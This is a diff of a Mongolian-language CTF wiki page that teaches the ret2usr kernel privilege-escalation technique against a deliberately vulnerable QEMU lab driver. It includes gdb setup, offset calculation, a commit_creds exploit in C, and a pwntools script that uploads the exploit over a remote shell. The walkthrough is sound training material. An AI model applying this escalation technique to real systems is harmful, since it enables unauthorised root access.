@@ -4,33 +4,46 @@ description: Эмзэг kernel драйверийн stack overflow-оор return
 pagefind: false
 ---
 
-Userland pwn нь нэг **процессыг** эвддэг бол **kernel pwn** нь үйлдлийн системийн цөмийг (**kernel**) эвдэж
-**бүх системийн эрх (root)** авна. Энэ бол kernel-ийн анхны техник — **ret2usr** (return-to-user): kernel-ийн
-stack overflow-оор return address-ийг **userland дахь өөрсдийн код** руу чиглүүлж, kernel эрхээр (ring 0) ажиллуулна.
+**Userland pwn** нь нэг **процессыг** эвддэг бол **kernel pwn** нь үйлдлийн системийн цөм (**kernel**)-ийг эвдэж
+**бүх системийн эрх (root)** авна.
+
+Энэ хуудсанд kernel pwn-ий хамгийн анхны техник болох **ret2usr** (return-to-user)-ийг үзнэ. Kernel-ийн stack
+overflow-оор return address-ийг **userland дахь өөрсдийн код** руу чиглүүлж, тэр кодыг **kernel эрхээр (ring 0)**
+ажиллуулна.
 
 [ret2text](../../userland/ret2text/)-тэй төстэй санаа — буцах хаягийг хянаж, сонгосон код руу үсрэх — гэхдээ энэ удаа
 **kernel дотор** бөгөөд зорилго нь root болох.
+
+:::caution[Туршилтын хуудас]
+Kernel сэдэв туршилтын шатандаа байгаа: энэ хуудас production sidebar-т харагдахгүй, хайлтад ч орохгүй.
+Агуулга нь өөрчлөгдөж болно.
+:::
 
 :::note[Юуны өмнө]
 - Userland pwn: [ret2text](../../userland/ret2text/) (stack overflow, return address), [calling convention](../../basics/calling-convention/)
 - Kernel pwn нь **QEMU виртуал машин** дотор ажиллана (socat сервер биш).
 :::
 
-## Kernel pwn-ийн орчин
+## Санаа
 
-| Хэсэг | Тайлбар |
-|-------|---------|
-| `bzImage` | Compile хийсэн Linux kernel (Linux 6.6.58) |
-| `rootfs.cpio.gz` | initramfs — BusyBox file system (эмзэг модуль, flag агуулна) |
-| `vuln.ko` | **Эмзэг kernel модуль**, `/dev/vuln` төхөөрөмж үүсгэнэ |
-| `run.sh` | QEMU-г эдгээрээр ачаалах скрипт |
+`/dev/vuln` драйверийн `ioctl` нь **хэрэглэгчийн өгсөн хэмжээгээр** kernel stack дээрх буфер руу хуулдаг тул
+**kernel stack overflow** үүснэ. Үүнийг ашиглах нь гурван алхамтай:
+
+1. Return address-ийг userland дахь өөрсдийн `escalate()` функц руу чиглүүлнэ. Kernel тэр кодыг **ring 0**-д ажиллуулна.
+2. `escalate()` нь `commit_creds(&init_cred)`-оор процессыг **root** болгоно.
+3. `swapgs; iretq`-ээр userland руу буцаж **shell** нээнэ.
 
 Зорилго: QEMU дотор **эрхгүй хэрэглэгч (uid 1000)**-ээр эхэлж, kernel-ийн алдааг ашиглан **root (uid 0)** болж
 `/root/flag.txt`-ийг унших.
 
 :::caution[Intro — хамгаалалт унтраалттай]
-Энэ анхны бодлогод kernel-ийн хамгаалалтууд (**KASLR, SMEP, SMAP, KPTI, stack canary**) унтраалттай. Тус бүр нь
-юу хийдэг, хэрхэн тойрдгийг доорх [Хамгаалалт](#хамгаалалт) хэсэгт үзнэ.
+Энэ анхны бодлогод kernel-ийн хамгаалалтууд (**KASLR, SMEP, SMAP, KPTI, stack canary**) унтраалттай:
+
+- `run.sh`-ийн `-append` дахь `nokaslr nopti` нь **KASLR, KPTI**-г унтраана.
+- `-cpu qemu64` CPU нь **SMEP, SMAP**-г дэмждэггүй тул тэдгээр огт асахгүй.
+- Модуль `-fno-stack-protector`-оор compile хийгдсэн тул **canary** байхгүй.
+
+Тус бүр нь юу хийдэг, хэрхэн тойрдгийг доорх [Хамгаалалт](#хамгаалалт) хэсэгт үзнэ.
 :::
 
 ## Бодлого
@@ -43,28 +56,22 @@ stack overflow-оор return address-ийг **userland дахь өөрсдийн
 | [`bzImage`](https://github.com/computer-communication-security-club/ctf-wiki/raw/main/challenges/pwn/kernel/ret2usr/bzImage) | Бэлэн kernel |
 | [`rootfs.cpio.gz`](https://github.com/computer-communication-security-club/ctf-wiki/raw/main/challenges/pwn/kernel/ret2usr/rootfs.cpio.gz) | initramfs (BusyBox + `vuln.ko` + flag) |
 | [`run.sh`](https://github.com/computer-communication-security-club/ctf-wiki/blob/main/challenges/pwn/kernel/ret2usr/run.sh) | QEMU ачаалах (local) |
+| [`Makefile`](https://github.com/computer-communication-security-club/ctf-wiki/blob/main/challenges/pwn/kernel/ret2usr/Makefile) | `vuln.ko`-г `KDIR` kernel source-оор дахин build хийх (`-fno-stack-protector`) |
 | [`Dockerfile`](https://github.com/computer-communication-security-club/ctf-wiki/blob/main/challenges/pwn/kernel/ret2usr/Dockerfile), [`start.sh`](https://github.com/computer-communication-security-club/ctf-wiki/blob/main/challenges/pwn/kernel/ret2usr/start.sh) | Сервер (remote) — холбогдоход VM shell өгнө |
 
-Ажиллуулах (`qemu-system-x86_64` хэрэгтэй):
+Local-д `qemu-system-x86_64` хэрэгтэй:
 
 ```console
 $ cd challenges/pwn/kernel/ret2usr
 $ ./run.sh                 # эрхгүй (uid 1000) shell руу буулгана
-[ boot complete; /dev/vuln ready; эрхгүй хэрэглэгч (uid 1000) ]
+[ /dev/vuln ready; эрхгүй хэрэглэгч (uid 1000) ]
 / $ id
 uid=1000 gid=1000
 / $ cat /root/flag.txt
 cat: can't open '/root/flag.txt': Permission denied
 ```
 
-Exploit-ээ VM-д оруулахын тулд `run.sh`-д дамжуулна (rootfs-д `/exploit` болгон нэмж **автоматаар ажиллуулна**):
-
-```console
-$ musl-gcc -static -o exploit exploit.c    # эсвэл gcc -static (томдоно)
-$ ./run.sh exploit
-```
-
-**Сервер (remote) хувилбар.** Challenge-ийг Docker image хэлбэрээр ажиллуулж болно. Холбогдоход шууд
+**Сервер (remote).** Challenge-ийг Docker image хэлбэрээр ажиллуулж болно. Холбогдоход шууд
 эрхгүй (uid 1000) **бүрэн shell** өгнө (хугацааны хязгааргүй):
 
 ```console
@@ -73,69 +80,6 @@ $ nc localhost 1337
 [ /dev/vuln ready; эрхгүй хэрэглэгч (uid 1000) ]
 / $
 ```
-
-#### Compiled exploit-ийг remote руу дамжуулах
-
-Remote-д **compiler байхгүй** (жижиг initramfs), тиймээс exploit-ээ өөр дээрээ **static** болгон compile
-хийгээд гарсан **binary**-г shell рүү хуулж авчирна. `/tmp` нь бичигдэх (`1777`) тул тэнд хадгална.
-
-:::tip[musl ашигла]
-glibc-ийн static binary том (~870 KB) тул base64 нь ~1.1 MB болж paste удаан/эвдрэлтэй. **`musl-gcc`**-ээр
-угсарвал ижил exploit дөнгөж **~48 KB** (base64 ~65 KB) болж дамжуулалт хурдан, найдвартай. Тохируулах:
-`sudo apt install musl-tools`.
-:::
-
-Хамгийн энгийн арга — binary-г **base64** болгоод `nc` shell дотор буцаан задлах. Хоёр зүйл чухал:
-
-- base64-ийг **мөр болгон таслана** (`-w0` БИШ). tty нэг input мөрөнд ~4 KB-аас илүүг оруулахгүй тул
-  нэг урт мөр таслагдана. Энгийн `base64` (coreutils) 76 тэмдэгтээр таслдаг — яг тохирно.
-- shell prompt гарч ирсний **дараа** paste хийнэ. Ачаалж дуусаагүй байхад илгээвэл алдагдана.
-
-```console
-# local дээр:
-$ musl-gcc -static -o exploit exploit.c    # жижиг static binary
-$ base64 exploit > e.b64                    # 76 тэмдэгтээр тасарсан (-w0 БИШ!)
-
-# remote shell дотор (prompt гарсны дараа):
-/ $ base64 -d > /tmp/e << 'EOF'
-<e.b64-ийн агуулгыг энд буулгана>
-EOF
-/ $ chmod +x /tmp/e && /tmp/e
-[+] root авлаа!
-/ # cat /root/flag.txt
-```
-
-Том binary-гийн base64 заримдаа эвдэрдэг тул шалгаж болно — хоёр тал ижил байх ёстой:
-
-```console
-# local:  sha1sum exploit
-# remote: sha1sum /tmp/e
-```
-
-Бүгдийг автоматжуулах **pwntools template** (local талд ажиллана):
-
-```python
-#!/usr/bin/env python3
-from pwn import *
-
-io = remote('localhost', 1337)                   # эсвэл remote(HOST, PORT)
-io.recvuntil(b'uid 1000')                         # VM shell бэлэн болтол хүлээнэ
-
-data = read('exploit')                            # local static binary
-b64  = b64e(data)
-wrapped = '\n'.join(b64[i:i+76] for i in range(0, len(b64), 76))  # tty мөрийн хязгаарт багтаана
-
-io.sendlineafter(b'$ ', b"base64 -d > /tmp/e << 'EOF'")
-io.sendline(wrapped.encode())
-io.sendline(b'EOF')
-io.sendlineafter(b'$ ', b'chmod +x /tmp/e && /tmp/e')
-io.interactive()                                  # root shell → cat /root/flag.txt
-```
-
-:::tip[gdb-ээр debug хийх]
-`run.sh`-ийн qemu мөрөнд `-s` нэмбэл QEMU `localhost:1234` дээр gdb server нээнэ. `target remote :1234`-ээр холбогдоно.
-Серверт KVM шаардлагагүй — QEMU нь TCG (software) горимд ажиллана.
-:::
 
 :::caution[Spoiler]
 Доорх хэсэгт бодолт байгаа. Эхлээд өөрөө оролдоод үзээрэй!
@@ -179,10 +123,56 @@ static long vuln_ioctl(struct file *f, unsigned int cmd, unsigned long arg) {
 
 `CMD_STORE` нь `r.size` байтыг 0x100 байтын stack буфер `buf` руу хуулна — **хэмжээ шалгахгүй** тул kernel stack overflow.
 
-### 2. Offset олох
+:::note[`0x7fffffff` шалгалт]
+Доорх disassemble-д `cmp rdx,0x7fffffff; ja … ud2` харагдана. Энэ нь kernel-ийн `copy_from_user`/`copy_to_user`
+дотор автоматаар орсон шалгалт: `INT_MAX`-аас том хэмжээ өгвөл kernel BUG болно. Буферийн 0x100 хэмжээг
+шалгадаггүй тул `0x118` байт ямар ч саадгүй хуулагдана.
+:::
 
-`vuln_ioctl`-ийг **gdb-ээр** харна. Kernel модулийг debug хийхэд QEMU-г `-s`-тэй ачаалж (gdbstub `:1234`),
-VM дотроос модулийн `.text` хаягийг аваад host дээрээс холбогдоно:
+### 2. Debug орчин бэлдэх
+
+Kernel-д userland шиг процесс бүрийг тусад нь ажиллуулдаггүй — бүхэл цөмийг QEMU-ийн **gdbstub**-аар debug
+хийнэ. `run.sh`-ийн qemu мөрөнд `-s` нэмбэл QEMU `localhost:1234` дээр gdb server нээнэ (`-S` нэмбэл CPU-г
+зогсоосон хэвээр эхэлж, эхнээс нь алхаж болно).
+
+gdb-д хоёр файл хэрэгтэй бөгөөд хоёулаа repo-д шууд байхгүй:
+
+- `vuln.ko` — `rootfs.cpio.gz` дотор байгаа тул гаргаж авна.
+- `vmlinux` — `bzImage` нь шахсан, symbol-гүй kernel. [vmlinux-to-elf](https://github.com/marin-m/vmlinux-to-elf)
+  нь kernel доторх `kallsyms` хүснэгтээс symbol-уудыг сэргээж gdb-д ачаалж болох ELF болгоно.
+
+```console
+$ gzip -dc rootfs.cpio.gz | cpio -i --quiet vuln.ko       # rootfs-оос модулийг гаргах
+$ pipx install git+https://github.com/marin-m/vmlinux-to-elf
+$ vmlinux-to-elf bzImage vmlinux                           # symbol-тэй vmlinux
+```
+
+QEMU-г `-s`-тэй ачаалаад host дээрээс gdb-г холбож, модулийн symbol-уудыг ачаална. `nokaslr` тул модулийн
+`.text` **тогтмол** `0xffffffffa0000000` хаягт ачаалагддаг. `vuln_ioctl` нь `.text`-ийн `+0x10`-д байна: эхний 16 байт
+нь `__pfx_vuln_ioctl` padding.
+
+```console
+$ gdb vmlinux
+(gdb) target remote :1234
+(gdb) add-symbol-file vuln.ko 0xffffffffa0000000
+(gdb) hbreak *0xffffffffa0000010                  # vuln_ioctl
+Hardware assisted breakpoint 1 at 0xffffffffa0000010
+(gdb) continue
+```
+
+Guest дотор `ioctl(fd, CMD_STORE, ...)` дуудагдмагц breakpoint зогсож, `bt`, `info registers`, `x/gx $rsp`-ээр
+kernel-ийн төлөвийг харж болно.
+
+:::caution[Kernel debug-ийн онцлог]
+- QEMU-г TCG (software) горимд ажиллуулбал gdbstub breakpoint-ийг өөрөө удирддаг тул `break`, `hbreak` хоёулаа
+  ажиллана. KVM (`-enable-kvm`)-тэй үед software breakpoint найдваргүй тул **hardware breakpoint** (`hbreak`) хэрэглэнэ.
+- Guest дотор gdb байхгүй тул **userland exploit**-оо `printf`-ээр эсвэл host талаас `copy_from_user` дээр
+  breakpoint тавьж буферт орж буй өгөгдлийг хянаж debug хийнэ.
+:::
+
+### 3. Offset олох
+
+Модулийн ачаалагдсан хаягийг VM дотроос шалгаад, `vuln_ioctl`-ийг disassemble хийнэ:
 
 ```console
 / $ cat /sys/module/vuln/sections/.text      # VM дотор — модулийн ачаалагдсан хаяг
@@ -251,10 +241,17 @@ Dump of assembler code for function vuln_ioctl:
 End of assembler dump.
 ```
 
-Stack frame: `[rsp, rsp+0x10)` = `r` (16 байт), `[rsp+0x10, rsp+0x110)` = `buf` (0x100). `push rbp`, `push rbx`
-хийгдсэн тул return address нь `rsp+0x120`-д байна:
+Stack frame (`push rbp`, `push rbx` хийгдсэн тул return address нь `rsp+0x120`-д байна):
 
-```
+| Хаяг | Агуулга |
+|------|---------|
+| `rsp` … `rsp+0x10` | `r` (16 байт) |
+| `rsp+0x10` … `rsp+0x110` | `buf` (0x100) |
+| `rsp+0x110` | saved `rbx` |
+| `rsp+0x118` | saved `rbp` |
+| `rsp+0x120` | **return address** |
+
+```text
 offset = 0x120 − 0x10 = 0x110
 ```
 
@@ -265,7 +262,8 @@ offset = 0x120 − 0x10 = 0x110
 :::tip[gdb-ээр cyclic-оор олох]
 Disassemble уншихын оронд [userland](../../userland/ret2text/#4-offset-олох)-тай яг адил **cyclic pattern**-ээр ч
 offset-ийг олж болно. Pattern-ийг overflow-оор илгээхэд kernel `ret` хийх гэж буй утга нь pattern-ийн тодорхой
-хэсэг болно. (Module-ийн `.text` нь read-only тул software breakpoint биш **hardware breakpoint** `hbreak` хэрэглэнэ.)
+хэсэг болно. (Доор **hardware breakpoint** `hbreak` хэрэглэв. Энэ нь QEMU-ийн TCG болон KVM горимд хоёуланд
+ажилладаг. TCG горимд энгийн `break` ч ажиллана.)
 
 ```ansi
 [1;31mpwndbg>[0m cyclic 0x200
@@ -287,7 +285,7 @@ Breakpoint 1, [34m0xffffffffa0000098[0m in [33mvuln_ioctl[0m ()
 `cyclic -l` хийж болно.
 :::
 
-### 3. ret2usr санаа
+### 4. ret2usr төлөвлөгөө
 
 root болох хамгийн энгийн арга: kernel дотор `commit_creds(&init_cred)` дуудах. `init_cred` нь init процессын
 **бүх эрхтэй (root)** credential. **SMEP унтраалттай** тул kernel (ring 0)-д **userland код** ажиллуулж болно —
@@ -300,22 +298,33 @@ root болох хамгийн энгийн арга: kernel дотор `commit_
 
 ![ret2usr урсгал: ① vuln_ioctl-ийн дарагдсан return address нь userland руу буцаана (SMEP унтраалттай тул ring 0 хэвээр); ② escalate() userland функц commit_creds(&init_cred) дуудаж процессыг root болгоно; ③ swapgs; iretq-ээр userland руу цэвэрхэн буцна; ④ win() нь uid 0-оор system("/bin/sh") дуудаж root shell нээнэ.](../../../../assets/pwn/ret2usr-flow.svg)
 
-### 4. Kernel хаяг олох
+### 5. Kernel хаяг олох
 
-KASLR унтраалттай тул хаяг тогтмол. `/proc/kallsyms`-аас:
+KASLR унтраалттай тул хаяг тогтмол. Гэхдээ VM дотор эрхгүй (uid 1000) хэрэглэгч `/proc/kallsyms`-оос жинхэнэ
+хаягийг харж чадахгүй: kernel нь root биш хэрэглэгчид бүх хаягийг `0` болгож харуулдаг.
 
 ```console
-$ grep -E ' (commit_creds|init_cred)$' /proc/kallsyms
+/ $ grep -E ' (commit_creds|init_cred)$' /proc/kallsyms
+0000000000000000 T commit_creds
+0000000000000000 D init_cred
+```
+
+Тиймээс хаягийг host дээрээс, [2-р алхамд](#2-debug-орчин-бэлдэх) гаргасан `vmlinux`-аас авна:
+
+```console
+$ nm vmlinux | grep -E ' (commit_creds|init_cred)$'
 ffffffff810bcf80 T commit_creds
 ffffffff82a52f80 D init_cred
 ```
+
+gdb-ээр холбогдсон бол `p &commit_creds`, `p &init_cred`-ээр ч мөн гаргаж болно.
 
 :::note[prepare_kernel_cred(0) биш]
 Хуучин сурах бичигт `commit_creds(prepare_kernel_cred(0))` гэдэг. Linux **6.2+** дээр `prepare_kernel_cred(NULL)`
 нь өөр болсон (WARN өгөөд NULL буцаана) тул `commit_creds(&init_cred)`-ийг шууд ашиглав.
 :::
 
-### 5. Exploit
+### 6. Exploit
 
 ```c title="exploit.c" ins={44-56,62-68}
 // /dev/vuln — kernel stack overflow (ioctl) -> ret2usr privilege escalation.
@@ -400,7 +409,9 @@ int main(void) {
 - `main()` — `buf`-ийг `0x110` байт `A`-аар дүүргээд дараагийн 8 байтад `escalate`-ийн хаягийг тавьж
   `CMD_STORE` ioctl-ээр илгээнэ.
 
-### 6. Ажиллуулах
+### 7. Local-д ажиллуулах
+
+`run.sh`-д exploit-оо дамжуулбал rootfs-д `/exploit` болгон нэмж, boot хийнгүүт uid 1000-аар **автоматаар ажиллуулна**:
 
 ```console
 $ musl-gcc -static -o exploit exploit.c    # эсвэл gcc -static (томдоно)
@@ -417,42 +428,63 @@ FLAG{ret2usr_kernel_pr1v_esc}
 
 Эрхгүй хэрэглэгчээс kernel-ийн алдаагаар **root** боллоо.
 
-## Debug хийх
+### 8. Remote дээр ажиллуулах
 
-Kernel-д userland шиг процесс бүрийг тусад нь ажиллуулдаггүй — бүхэл цөмийг QEMU-ийн **gdbstub**-аар debug
-хийнэ. `run.sh`-ийн qemu мөрөнд `-s` нэмбэл QEMU `localhost:1234` дээр gdb server нээнэ (`-S` нэмбэл CPU-г
-зогсоосон хэвээр эхэлж, эхнээс нь алхаж болно).
+Remote-д **compiler байхгүй** (жижиг initramfs), тиймээс exploit-ээ өөр дээрээ **static** болгон compile
+хийгээд гарсан **binary**-г shell рүү хуулж авчирна. `/tmp` нь бичигдэх (`1777`) тул тэнд хадгална.
 
-gdb-г `vmlinux`-тэй холбоно:
-
-```console
-$ gdb vmlinux
-(gdb) target remote :1234
-```
-
-Дараа нь модулийн symbol-уудыг ачаална. `nokaslr` тул модуль **тогтмол** хаягт (`0xffffffffa0000000`,
-`.text` нь `+0x10`-д) ачаалагддаг — эсвэл guest дотроос `cat /sys/module/vuln/sections/.text`-ээр хараарай:
-
-```console
-(gdb) add-symbol-file vuln.ko 0xffffffffa0000010
-(gdb) break vuln_ioctl
-Breakpoint 1 at 0xffffffffa0000020
-(gdb) continue
-```
-
-Guest дотор exploit (эсвэл жижиг trigger) `ioctl(fd, CMD_STORE, ...)` дуудмагц breakpoint зогсоно. Тэндээс:
-
-- `bt`, `info registers`, `disassemble vuln_ioctl` — [section 2](#2-offset-олох)-ийн stack frame-ийг биетээр хар.
-- Return address дарагдахыг ажиглах: функцийн `ret` (`vuln_ioctl+0x88`) дээр **hbreak** тавиад `x/gx $rsp` —
-  энэ нь яг [section 2-ийн cyclic арга](#2-offset-олох).
-
-:::caution[Kernel debug-ийн онцлог]
-- Модулийн `.text` нь read-only тул software breakpoint суудаггүй — **hardware breakpoint** (`hbreak`) хэрэглэнэ.
-- Guest дотор gdb байхгүй тул **userland exploit**-оо `printf`-ээр эсвэл host талаас `copy_from_user` дээр
-  breakpoint тавьж буферт орж буй өгөгдлийг хянаж debug хийнэ.
-- `commit_creds`, `init_cred` зэрэг kernel symbol-уудын хаягийг `cat /proc/kallsyms` (root) эсвэл gdb дотор
-  `p &commit_creds`-ээр гаргана.
+:::tip[musl ашигла]
+glibc-ийн static binary том (~870 KB) тул base64 нь ~1.1 MB болж paste удаан/эвдрэлтэй. **`musl-gcc`**-ээр
+угсарвал ижил exploit дөнгөж **~48 KB** (base64 ~65 KB) болж дамжуулалт хурдан, найдвартай. Тохируулах:
+`sudo apt install musl-tools`.
 :::
+
+Хамгийн энгийн арга — binary-г **base64** болгоод `nc` shell дотор буцаан задлах. Хоёр зүйл чухал:
+
+- base64-ийг **мөр болгон таслана** (`-w0` БИШ). tty нэг input мөрөнд ~4 KB-аас илүүг оруулахгүй тул
+  нэг урт мөр таслагдана. Энгийн `base64` (coreutils) 76 тэмдэгтээр таслдаг — яг тохирно.
+- shell prompt гарч ирсний **дараа** paste хийнэ. Ачаалж дуусаагүй байхад илгээвэл алдагдана.
+
+```console
+# local дээр:
+$ musl-gcc -static -o exploit exploit.c    # жижиг static binary
+$ base64 exploit > e.b64                    # 76 тэмдэгтээр тасарсан (-w0 БИШ!)
+
+# remote shell дотор (prompt гарсны дараа):
+/ $ base64 -d > /tmp/e << 'EOF'
+<e.b64-ийн агуулгыг энд буулгана>
+EOF
+/ $ chmod +x /tmp/e && /tmp/e
+[+] root авлаа!
+/ # cat /root/flag.txt
+```
+
+Том binary-гийн base64 заримдаа эвдэрдэг тул шалгаж болно — хоёр тал ижил байх ёстой:
+
+```console
+$ sha1sum exploit          # local
+/ $ sha1sum /tmp/e         # remote
+```
+
+Бүгдийг автоматжуулах **pwntools template** (local талд ажиллана):
+
+```python
+#!/usr/bin/env python3
+from pwn import *
+
+io = remote('localhost', 1337)                   # эсвэл remote(HOST, PORT)
+io.recvuntil(b'uid 1000')                         # VM shell бэлэн болтол хүлээнэ
+
+data = read('exploit')                            # local static binary
+b64  = b64e(data)
+wrapped = '\n'.join(b64[i:i+76] for i in range(0, len(b64), 76))  # tty мөрийн хязгаарт багтаана
+
+io.sendlineafter(b'$ ', b"base64 -d > /tmp/e << 'EOF'")
+io.sendline(wrapped.encode())
+io.sendline(b'EOF')
+io.sendlineafter(b'$ ', b'chmod +x /tmp/e && /tmp/e')
+io.interactive()                                  # root shell → cat /root/flag.txt
+```
 
 ## Хамгаалалт
 
@@ -465,6 +497,9 @@ Guest дотор exploit (эсвэл жижиг trigger) `ioctl(fd, CMD_STORE, .
 | **SMAP** | Ring 0-д **userland өгөгдөл** хандахыг хориглоно | ROP chain-ийг kernel санах ойд байрлуулах |
 | **KPTI** | Kernel/user page table тусгаарлана | Буцахад тусгай **trampoline** (`swapgs_restore_regs_and_return_to_usermode`) |
 | **Stack canary** | Overflow-ийг `ret`-ээс өмнө барина | Canary-г **leak** хийх (`CMD_FETCH`) |
+
+Хамгаалалтуудыг өөрөө асааж туршихдаа `run.sh`-ийн `-append`-аас `nokaslr nopti`-г хасаж, `-cpu qemu64`-ийг
+`-cpu qemu64,+smep,+smap` болгоно. Тэгвэл энэ хуудасны exploit ажиллахаа болино.
 
 `CMD_FETCH` (хэмжээ шалгахгүй унших) нь эдгээр leak-үүдийг хийх боломжийг олгодог — дараагийн бодлогуудад ашиглана.
 
